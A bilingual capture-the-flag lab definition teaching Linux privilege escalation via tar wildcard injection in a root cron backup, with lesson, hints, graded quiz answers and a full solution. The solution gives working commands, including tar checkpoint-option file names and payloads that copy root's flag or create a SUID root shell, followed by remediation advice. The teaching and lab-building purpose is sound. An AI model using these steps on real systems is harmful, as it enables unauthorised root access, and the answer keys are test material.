@@ -1,0 +1,267 @@
+id: pe06-wildcard
+path: privesc
+area: privesc
+level: medio
+score: 5
+order: 6
+tags: [privesc, wildcard-injection, tar, cron]
+guides: [linux-base, privesc-linux, report]
+cwes: [78]
+title: {it: "PE06 · Da utente a root con una wildcard e tar", en: "PE06 · From user to root with a wildcard and tar"}
+summary:
+  it: "Un backup pianificato gira come root ogni minuto ed esegue `tar czf ... *` in una cartella dove puoi scrivere. Crea file con nomi che sembrano opzioni di tar e fagli eseguire il tuo codice come root."
+  en: "A scheduled backup runs as root every minute and executes `tar czf ... *` in a folder you can write to. Create files whose names look like tar options and make it run your code as root."
+lesson:
+  it: |
+    ## Le wildcard non sono solo "tutti i file"
+    Quando la shell incontra una **wildcard** come `*`, la espande nell'elenco dei nomi di file presenti
+    nella cartella corrente, **in ordine alfabetico**, e li passa al comando come argomenti separati. Il
+    comando non sa distinguere un argomento "nato" da un nome di file da uno scritto a mano: per lui sono
+    tutti e soli argomenti.
+
+    ## Il difetto: wildcard non quotata su file che controlli tu
+    Se un comando privilegiato gira con `*` **non quotata** in una cartella dove un utente non privilegiato
+    può **creare file**, quell'utente può scegliere i nomi dei file. E se sceglie nomi che **coincidono con
+    le opzioni** del comando, quelle opzioni verranno interpretate. È la **wildcard injection**, un caso di
+    *argument injection* (CWE-78).
+
+    ## Il caso di questo lab: tar --checkpoint
+    `tar` ha due opzioni pensate per i messaggi di avanzamento ma perfette per l'attacco:
+    ```
+    --checkpoint=1                      # emette un "checkpoint" ogni record
+    --checkpoint-action=exec=<comando>  # a ogni checkpoint ESEGUE un comando
+    ```
+    Se riesci a far comparire, tra i file archiviati, due file chiamati esattamente
+    `--checkpoint=1` e `--checkpoint-action=exec=sh runme.sh`, la `*` li espande e tar li legge come
+    opzioni: al primo checkpoint esegue `sh runme.sh`. Lo esegue con i privilegi di **chi lancia tar** —
+    qui **root**. Ti basta quindi un terzo file, `runme.sh`, con il tuo payload.
+
+    ## Dove si guarda
+    ```
+    cat /etc/crontab; ls -la /etc/cron.d; cat /etc/cron.d/*     # lavori pianificati e con quale utente
+    cat /opt/backup.sh                                          # com'e scritto il comando? la * e quotata?
+    ls -ld /opt/share                                           # puoi scrivere nella cartella del backup?
+    ```
+    La guida *Privilege escalation Linux* ha la checklist completa (cron e wildcard sono tra le prime voci).
+  en: |
+    ## Wildcards are not just "all the files"
+    When the shell meets a **wildcard** like `*`, it expands it into the list of file names in the current
+    directory, **in alphabetical order**, and passes them to the command as separate arguments. The command
+    cannot tell an argument that "came from" a file name from one typed by hand: to it they are all just
+    arguments.
+
+    ## The flaw: an unquoted wildcard over files you control
+    If a privileged command runs an **unquoted** `*` in a directory where an unprivileged user can **create
+    files**, that user gets to pick the file names. And if they pick names that **match the command's
+    options**, those options get interpreted. This is **wildcard injection**, a case of *argument injection*
+    (CWE-78).
+
+    ## This lab's case: tar --checkpoint
+    `tar` has two options meant for progress messages but perfect for the attack:
+    ```
+    --checkpoint=1                      # emits a "checkpoint" every record
+    --checkpoint-action=exec=<command>  # on each checkpoint it RUNS a command
+    ```
+    If you can make two files named exactly `--checkpoint=1` and `--checkpoint-action=exec=sh runme.sh`
+    appear among the archived files, the `*` expands them and tar reads them as options: at the first
+    checkpoint it runs `sh runme.sh`. It runs it with the privileges of **whoever launched tar** — here
+    **root**. So all you need is a third file, `runme.sh`, holding your payload.
+
+    ## Where to look
+    ```
+    cat /etc/crontab; ls -la /etc/cron.d; cat /etc/cron.d/*     # scheduled jobs and which user they run as
+    cat /opt/backup.sh                                          # how is the command written? is the * quoted?
+    ls -ld /opt/share                                           # can you write in the backup's folder?
+    ```
+    The *Linux privilege escalation* guide has the full checklist (cron and wildcards are early items).
+briefing:
+  it: |
+    Hai un accesso SSH di basso livello sul server di backup della *Ditta Morandi*, **10.66.36.10**,
+    con le credenziali **utente / utente**.
+
+    Obiettivi:
+    1. leggi la flag dell'utente (`/home/utente/user.txt`);
+    2. trova il backup pianificato che gira come root, sfrutta una **wildcard non quotata** e **diventa root**;
+    3. leggi la flag finale (`/root/root.txt`) e annota **quale comando** viene abusato e **quale opzione**
+       di quel comando ti permette di eseguire codice.
+
+    Nota: il backup gira **una volta al minuto**, quindi dopo aver preparato i file potresti dover aspettare
+    fino a 60-70 secondi.
+  en: |
+    You have a low-level SSH access on *Ditta Morandi*'s backup server, **10.66.36.10**, with the
+    credentials **utente / utente**.
+
+    Goals:
+    1. read the user flag (`/home/utente/user.txt`);
+    2. find the scheduled backup that runs as root, abuse an **unquoted wildcard** and **become root**;
+    3. read the final flag (`/root/root.txt`) and note **which command** is abused and **which option** of
+       that command lets you run code.
+
+    Note: the backup runs **once a minute**, so after preparing the files you may need to wait up to 60-70
+    seconds.
+networks:
+  - {name: lan, subnet: 10.66.36.0/24, attacker: true}
+hosts:
+  - {name: box, build: box, hostname: box, ips: {lan: 10.66.36.10}, mem_mb: 64, cpus: 0.5}
+flags:
+  - {id: user, title: {it: "Accesso iniziale", en: "Initial access"}, points: 10, host: box, path: /home/utente/user.txt, owner: "utente:utente", mode: "0600"}
+  - {id: root, title: {it: "Root", en: "Root"}, points: 30, host: box, path: /root/root.txt, owner: "root:root", mode: "0600"}
+questions:
+  - {id: vuln, points: 5, prompt: {it: "Come si chiama la tecnica che sfrutta i nomi dei file espansi da `*` per iniettare argomenti a un comando?", en: "What is the technique that abuses file names expanded by `*` to inject arguments into a command called?"}, answers: ["wildcard injection", "wildcard", "argument injection", "globbing", "iniezione di argomenti", "re:wildcard|argument.inject|globbing"]}
+  - {id: comando, points: 5, prompt: {it: "Quale comando eseguito dal backup di root viene abusato?", en: "Which command run by root's backup is abused?"}, answers: ["tar", "/bin/tar", "/usr/bin/tar", "re:tar"]}
+  - {id: opzione, points: 10, prompt: {it: "Quale opzione di quel comando permette di eseguire codice a ogni checkpoint?", en: "Which option of that command lets you run code at each checkpoint?"}, answers: ["--checkpoint-action", "checkpoint-action", "checkpoint", "--checkpoint-action=exec", "re:checkpoint|checkpoint-action"]}
+hints:
+  - {cost: 3, text: {it: "Dopo l'accesso cerca i lavori pianificati: `cat /etc/crontab` e `ls -la /etc/cron.d`. Uno gira come root ogni minuto ed esegue `/opt/backup.sh`: leggilo con `cat`. Fa `cd /opt/share && tar czf ... *` — la `*` non e quotata.", en: "After login look for scheduled jobs: `cat /etc/crontab` and `ls -la /etc/cron.d`. One runs as root every minute and executes `/opt/backup.sh`: read it with `cat`. It does `cd /opt/share && tar czf ... *` — the `*` is not quoted."}}
+  - {cost: 5, text: {it: "La `*` espande i nomi dei file di /opt/share e li passa a tar come argomenti. Tu puoi scrivere in /opt/share (`ls -ld /opt/share`): crea dei file i cui nomi coincidono con opzioni di tar e diventeranno argomenti di tar (che gira come root).", en: "The `*` expands the file names in /opt/share and passes them to tar as arguments. You can write in /opt/share (`ls -ld /opt/share`): create files whose names match tar options and they become tar arguments (running as root)."}}
+  - {cost: 8, text: {it: "Opzioni giuste: `--checkpoint=1` e `--checkpoint-action=exec=sh runme.sh`. Crea in /opt/share due file vuoti con quei nomi esatti e un `runme.sh` con il payload (es. `cp /root/root.txt /opt/share/root.out; chmod 644 /opt/share/root.out`). Aspetta ~70s e leggi `/opt/share/root.out`.", en: "The right options: `--checkpoint=1` and `--checkpoint-action=exec=sh runme.sh`. Create in /opt/share two empty files with those exact names plus a `runme.sh` with the payload (e.g. `cp /root/root.txt /opt/share/root.out; chmod 644 /opt/share/root.out`). Wait ~70s and read `/opt/share/root.out`."}}
+solution:
+  it: |
+    ## 1. Accesso iniziale
+    Dal terminale attaccante:
+    ```
+    ssh utente@10.66.36.10          # password: utente
+    cat ~/user.txt
+    cat ~/LEGGIMI.txt               # accenna a un backup automatico di /opt/share ogni minuto
+    id                              # utente normale: nessun sudo, nessun gruppo speciale
+    ```
+
+    ## 2. Trova il backup pianificato
+    ```
+    cat /etc/crontab
+    ls -la /etc/cron.d
+    cat /etc/cron.d/backup
+    # * * * * * root /opt/backup.sh   -> gira come root ogni minuto
+    cat /opt/backup.sh
+    # cd /opt/share && tar czf /opt/backup.tar.gz *   <- la * NON e quotata
+    ```
+    Lo script e di root e **non** e scrivibile da te (a differenza di un cron con script scrivibile): il
+    problema e la **wildcard `*` non quotata**, eseguita in una cartella dove **tu** puoi scrivere:
+    ```
+    ls -ld /opt/share
+    # drwxrwxrwt root root ...   -> world-writable (sticky): puoi creare file qui
+    ```
+
+    ## 3. Perche la wildcard porta a root
+    Quando il cron lancia `tar czf /opt/backup.tar.gz *`, la shell espande `*` nell'elenco dei file di
+    `/opt/share` e li passa a `tar` come argomenti. `tar` non distingue un nome di file da un'opzione: se tra
+    i file ce ne sono due chiamati come le opzioni `--checkpoint=1` e `--checkpoint-action=exec=sh runme.sh`,
+    tar le interpreta ed **esegue** `sh runme.sh` — come root. E la **wildcard injection** (argument
+    injection, CWE-78).
+
+    ## 4. Prepara i tre file e prendi root
+    In `/opt/share` crea il payload e i due "file-opzione" (il `--` di `touch` evita che i nomi vengano
+    scambiati per opzioni di touch):
+    ```
+    cd /opt/share
+    cat > runme.sh <<'EOF'
+    cp /root/root.txt /opt/share/root.out
+    chmod 644 /opt/share/root.out
+    EOF
+    touch -- '--checkpoint=1'
+    touch -- '--checkpoint-action=exec=sh runme.sh'
+    ls -la
+    ```
+    Ora aspetta che scatti il minuto successivo (fino a ~60-70 secondi) e leggi la flag esfiltrata:
+    ```
+    sleep 70
+    cat /opt/share/root.out        # <- la flag di /root/root.txt, ora leggibile da te
+    ```
+    In alternativa il payload poteva aprirti una shell SUID di root:
+    ```
+    cat > runme.sh <<'EOF'
+    cp /bin/bash /opt/share/rootbash
+    chmod 4755 /opt/share/rootbash
+    EOF
+    # (stessi due file --checkpoint*, poi)
+    sleep 70
+    /opt/share/rootbash -p         # euid=0
+    id
+    cat /root/root.txt
+    ```
+    (`-p` evita che bash abbassi i privilegi.)
+
+    ## Perche succede e come si corregge
+    - **Wildcard non quotata in un comando privilegiato** (CWE-78, *argument/command injection*): non usare
+      mai `*` non quotata in script che girano come root. Rimedio: passare elenchi di file **assoluti** o
+      generati in modo sicuro, oppure anteporre `--` per fermare l'analisi delle opzioni e usare `./` davanti
+      ai nomi (`tar czf /opt/backup.tar.gz -- ./*` o, meglio, `find . -type f -print0 | tar czf ... --null -T -`).
+    - **Backup di root su cartelle scrivibili dagli utenti**: non far girare come root operazioni su directory
+      che utenti non privilegiati controllano. Rimedio: il backup deve agire su cartelle di cui root e il solo
+      proprietario, o girare con un utente di servizio a privilegi minimi (CWE-250/269).
+    - **Cartella world-writable**: `chmod 1777 /opt/share` apre la porta. Rimedio: permessi minimi necessari,
+      proprieta e gruppo corretti, e separazione tra cio che gli utenti scrivono e cio che root elabora.
+  en: |
+    ## 1. Initial access
+    From the attacker terminal:
+    ```
+    ssh utente@10.66.36.10          # password: utente
+    cat ~/user.txt
+    cat ~/LEGGIMI.txt               # mentions an automatic backup of /opt/share every minute
+    id                              # a normal user: no sudo, no special groups
+    ```
+
+    ## 2. Find the scheduled backup
+    ```
+    cat /etc/crontab
+    ls -la /etc/cron.d
+    cat /etc/cron.d/backup
+    # * * * * * root /opt/backup.sh   -> runs as root every minute
+    cat /opt/backup.sh
+    # cd /opt/share && tar czf /opt/backup.tar.gz *   <- the * is NOT quoted
+    ```
+    The script is root-owned and **not** writable by you (unlike a cron with a writable script): the problem
+    is the **unquoted wildcard `*`**, executed in a folder where **you** can write:
+    ```
+    ls -ld /opt/share
+    # drwxrwxrwt root root ...   -> world-writable (sticky): you can create files here
+    ```
+
+    ## 3. Why the wildcard leads to root
+    When cron runs `tar czf /opt/backup.tar.gz *`, the shell expands `*` into the list of files in
+    `/opt/share` and passes them to `tar` as arguments. `tar` cannot tell a file name from an option: if two
+    of the files are named like the options `--checkpoint=1` and `--checkpoint-action=exec=sh runme.sh`, tar
+    interprets them and **runs** `sh runme.sh` — as root. This is **wildcard injection** (argument injection,
+    CWE-78).
+
+    ## 4. Prepare the three files and take root
+    In `/opt/share` create the payload and the two "option files" (`touch`'s `--` keeps the names from being
+    mistaken for touch options):
+    ```
+    cd /opt/share
+    cat > runme.sh <<'EOF'
+    cp /root/root.txt /opt/share/root.out
+    chmod 644 /opt/share/root.out
+    EOF
+    touch -- '--checkpoint=1'
+    touch -- '--checkpoint-action=exec=sh runme.sh'
+    ls -la
+    ```
+    Now wait for the next minute to tick (up to ~60-70 seconds) and read the exfiltrated flag:
+    ```
+    sleep 70
+    cat /opt/share/root.out        # <- the content of /root/root.txt, now readable by you
+    ```
+    Alternatively the payload could drop you a SUID root shell:
+    ```
+    cat > runme.sh <<'EOF'
+    cp /bin/bash /opt/share/rootbash
+    chmod 4755 /opt/share/rootbash
+    EOF
+    # (same two --checkpoint* files, then)
+    sleep 70
+    /opt/share/rootbash -p         # euid=0
+    id
+    cat /root/root.txt
+    ```
+    (`-p` keeps bash from dropping privileges.)
+
+    ## Why it happens and how to fix it
+    - **Unquoted wildcard in a privileged command** (CWE-78, *argument/command injection*): never use an
+      unquoted `*` in scripts that run as root. Fix: pass **absolute** or safely-generated file lists, or put
+      `--` before the names to stop option parsing and prefix names with `./` (`tar czf /opt/backup.tar.gz -- ./*`
+      or, better, `find . -type f -print0 | tar czf ... --null -T -`).
+    - **Root backups over user-writable folders**: do not run as root over directories that unprivileged
+      users control. Fix: the backup must act on folders owned solely by root, or run as a least-privilege
+      service account (CWE-250/269).
+    - **World-writable folder**: `chmod 1777 /opt/share` opens the door. Fix: least privilege on permissions,
+      correct owner and group, and separation between what users write and what root processes.
